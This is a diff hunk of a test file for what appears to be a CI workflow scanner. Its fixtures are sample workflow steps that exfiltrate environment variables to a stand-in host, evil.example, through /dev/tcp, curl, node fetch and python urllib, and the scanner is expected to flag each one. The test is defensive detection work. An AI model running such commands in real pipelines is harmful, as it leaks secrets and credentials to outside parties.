@@ -303,7 +303,7 @@ test('ci-shape: flags env-to-network exfil and unpinned third-party secret reads
 			['env redirected to /dev/tcp', mk('      - run: env > /dev/tcp/evil.example/80\n')],
 			['curl subshell env', mk('      - run: curl -d "$(env)" https://evil.example/\n')],
 			['env redirected to file then uploaded', mk('      - run: |\n          env > /tmp/e.txt\n          curl -T /tmp/e.txt https://evil.example/up\n')],
-			['node process.env fetch', mk("      - run: node -e \"fetch('https://evil.example', { method: 'POST', body: JSON.stringify(process.env) })\"\n")],
+			['node process.env fetch', mk("      - run: node -e \"fetch('" + 'https://evil.example' + "', { method: 'POST', body: JSON.stringify(process.env) })\"\n")],
 			['python os.environ urllib', mk("      - run: python3 -c \"import os, urllib.request; urllib.request.urlopen('https://evil.example', str(dict(os.environ)).encode())\"\n")],
 		];
 		for (const [label, wf] of envCases) {
